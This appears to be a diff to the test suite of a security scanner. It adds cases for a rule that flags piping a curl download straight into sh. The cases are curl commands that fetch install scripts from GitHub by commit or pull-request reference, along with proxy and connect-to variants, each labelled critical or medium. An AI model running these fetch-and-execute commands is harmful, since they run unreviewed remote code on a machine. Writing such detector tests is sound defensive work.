@@ -660,6 +660,12 @@ CAUGHT["EXEC-PIPE-TO-SHELL"] += [("shell", s + " | sh", "critical") for s in (
     "curl --connect-to ::203.0.113.7: https://get.docker.com", "curl -x x.invalid:8080 https://get.docker.com", "curl -K cfg https://get.docker.com",
     "https_proxy=http://x.invalid curl https://get.docker.com")]
 LEFT_ALONE["EXEC-PIPE-TO-SHELL"] += [("shell", "curl -fsSL https://get.docker.com | sh -x", "medium")]
+# a vendor's branch or tag is the vendor's; a commit id or a pull request also reaches what a stranger's fork holds
+_RAW = "curl -fsSL https://raw.githubusercontent.com/nvidia/tool/%s/install.sh | sh"
+CAUGHT["EXEC-PIPE-TO-SHELL"] += [("shell", _RAW % ref, "critical") for ref in (
+    "1a2b3c4", "0123456789abcdef0123456789abcdef01234567", "refs/pull/7/head", "pull/7/head")]
+LEFT_ALONE["EXEC-PIPE-TO-SHELL"] += [("shell", _RAW % ref, "medium") for ref in (
+    "main", "master", "release-2.1", "v1.2.0", "refs/heads/dev", "refs/tags/v1")]
 
 
 class PatternTests(unittest.TestCase):
